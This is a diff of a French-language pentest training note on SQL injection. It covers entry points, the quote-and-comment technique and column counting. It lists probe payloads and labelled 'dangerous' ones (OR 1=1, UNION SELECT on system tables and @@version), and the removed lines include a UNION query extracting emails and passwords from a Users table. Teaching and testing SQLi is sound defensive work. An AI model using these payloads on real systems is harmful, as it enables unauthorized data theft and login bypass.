@@ -27,11 +27,11 @@ Une faille SQLi survient lorsque l’application :
 
 ## Ce qu’il faut chercher à analyser dans l’application
 
-- Points d'entrée de l'interface : formulaire de connexion, paramètres des URL, 
-- Points de terminaison d'API (paramètres des méthodes GET/POST/...): interaction directe avec l'API (via l'utilisation d'un client REST comme Insomnia, ou en ligne de commande avec curl),
+- Points d'entrée de l'interface : formulaire de connexion, paramètres des URL,...
+- Points de terminaison d'API (paramètres des méthodes GET/POST/...): interaction directe avec l'API (via l'utilisation d'un client REST comme Insomnia, ou en ligne de commande avec curl)
 - La présence d’erreurs SQL révélées dans la réponse du serveur  
 - L'exécution simultanée par le serveur de base de données de plusieurs instructions SQL (séparées par des ";")
-- Le comportement anormal d’un champ : modification du nombre de résultats, comportements inattendus.  
+- Le comportement anormal d’un champ : modification du nombre de résultats, comportements inattendus  
 - La structure des résultats renvoyés par les requêtes comme le nombre de colonnes par exemple
 
 # 🧪 Tester / Observer / Analyser
@@ -48,25 +48,41 @@ Un paramètre d'entrée, non validé, est simplement ajouté à la requête ; un
 Les données proposées pour les charges utiles sont utilisées pour construire dynamiquement une requête SQL qui comporte une clause WHERE contournable (forcée l'évaluation systématique à Vrai).
 L'usage de la paire de tirets "--" indique que ce qui suit est à traiter en tant que commentaire
 
-`<entrée initiale>' <commande SQL> --` : le caractère ' permet la fermeture de l'entrée utilisateur attendu concaténée à au code. 
+`<entrée initiale>' <commande SQL> --` : le caractère ' permet la fermeture de l'entrée utilisateur attendu concaténée à au code.
+ 
 <img width="781" height="440" alt="image" src="https://github.com/user-attachments/assets/3e7940a9-d7d4-4d80-b868-8251ac43589e" />
 source : [portswigger](https://portswigger.net/web-security/sql-injection)
 
-### 🧪 Exemples de payload(s) neutres (non dangereux) pour vérifier un comportement
+### 🧪 Exemples de payload(s) neutres (non dangereux) pour vérifier un comportement 
 `'` : permet de tester le caractère spécial pour sonder la validation (login email du formulaire de connexion)
 
 `'"))'))` : permettent de détecter la présence d’une SQLi
 
 
 ### 🚫 Exemples de payload(s) dangereux
-`' OR 1=1--`
 
-'`)) UNION SELECT '1'-- ')) UNION SELECT '1','2'--')) UNION SELECT '1','2','3','4','5','6','7','8','9'--`
+`' OR 1=1--` : permet de forcer une clause `WHERE` à Vrai (`OR 1=1`) et commente la suite `--`
+
+> Modification du comportement de la requête ce qui peut conduire à un résultat plus conséquent en terme de données 
+
+`' UNION SELECT nom_champ1, nom_chammp2 FROM autre_table--` : permet de récupérer des données provenant d'une autre table
+ 
+> Le mot clé `UNION` permet d'exécuter un SELECT additionnel et de concaténer le résultat à la celui de la requête initiale. Attention, le nombre de champ projetés dans chacun des SELECT doit être identique. 
+
+`' UNION SELECT * FROM information_schema.tables` : cette autre table peut correspondre à une table système (dépend du SGBD)
+`' UNION SELECT @@version--` : version de la base de données en MySQL
 
 
-`qwert')) UNION SELECT sql,'2','3','4','5','6','7','8','9' FROM sqlite_master--`
-
-`')) UNION SELECT id,email,password,'4','5','6','7','8','9' FROM Users--`
+`' UNION SELECT '1'-- `
+`' UNION SELECT '1','2'-- `
+`' UNION SELECT NULL,NULL,NULL--`
+`etc.`
+> Pour déterminer le nombre de colonnes requises
+ 
+ou avec `ORDER BY`
+`' ORDER BY 1--`
+`' ORDER BY 2--`
+`' ORDER BY 3--`
 
 
 # 🏱 Attendus du pentest
